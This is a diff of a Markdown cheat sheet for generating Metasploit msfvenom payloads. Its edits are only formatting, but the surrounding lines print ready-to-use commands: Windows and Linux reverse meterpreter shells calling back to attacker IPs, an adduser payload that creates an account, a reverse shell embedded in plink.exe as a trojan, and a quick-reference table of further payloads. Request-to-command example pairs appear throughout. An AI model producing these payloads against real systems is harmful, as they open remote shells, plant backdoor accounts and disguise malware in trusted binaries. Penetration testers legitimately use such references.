@@ -29,7 +29,7 @@ msfvenom -p <PAYLOAD> -e <ENCODER> -f <FORMAT> -i <ENCODE_COUNT> LHOST=<IP> LPOR
 ### Key Parameters
 
 | Parameter | Description |
-|-----------|-------------|
+| -----------|-------------|
 | `-p` | Payload type |
 | `-e` | Encoder (e.g., `shikata_ga_nai`) |
 | `-f` | Output format (exe, elf, macho, raw, etc.) |
@@ -61,6 +61,7 @@ msfvenom -p windows/meterpreter/reverse_tcp LHOST=<ATTACKER_IP> LPORT=<PORT> -f 
 ```
 
 **Example:**
+
 - Input: "Create a Windows reverse meterpreter shell to 192.168.1.100 on port 4444"
 - Output: `msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.100 LPORT=4444 -f exe > reverse.exe`
 
@@ -89,6 +90,7 @@ msfvenom -p windows/adduser USER=<USERNAME> PASS=<PASSWORD> -f exe > adduser.exe
 ```
 
 **Example:**
+
 - Input: "Create a payload that adds user 'admin' with password 'SecurePass123'"
 - Output: `msfvenom -p windows/adduser USER=admin PASS=SecurePass123 -f exe > adduser.exe`
 
@@ -127,6 +129,7 @@ msfvenom -p windows/shell_reverse_tcp LHOST=<IP> LPORT=<PORT> -x <TEMPLATE_EXE> 
 ```
 
 **Example:**
+
 - Input: "Embed a reverse shell in plink.exe pointing to 10.0.0.5:8080"
 - Output: `msfvenom -p windows/shell_reverse_tcp LHOST=10.0.0.5 LPORT=8080 -x /usr/share/windows-binaries/plink.exe -f exe -o plinkmeter.exe`
 
@@ -258,7 +261,7 @@ PrependSetuid=True         # Execute with SUID privileges
 ## Quick Reference Table
 
 | Platform | Payload | Format | Command |
-|----------|---------|--------|--------|
+| ----------|---------|--------|--------|
 | Windows | Meterpreter Reverse | exe | `msfvenom -p windows/meterpreter/reverse_tcp LHOST=IP LPORT=PORT -f exe > payload.exe` |
 | Windows | CMD Reverse | exe | `msfvenom -p windows/shell/reverse_tcp LHOST=IP LPORT=PORT -f exe > payload.exe` |
 | Linux x86 | Meterpreter Reverse | elf | `msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=IP LPORT=PORT -f elf > payload.elf` |
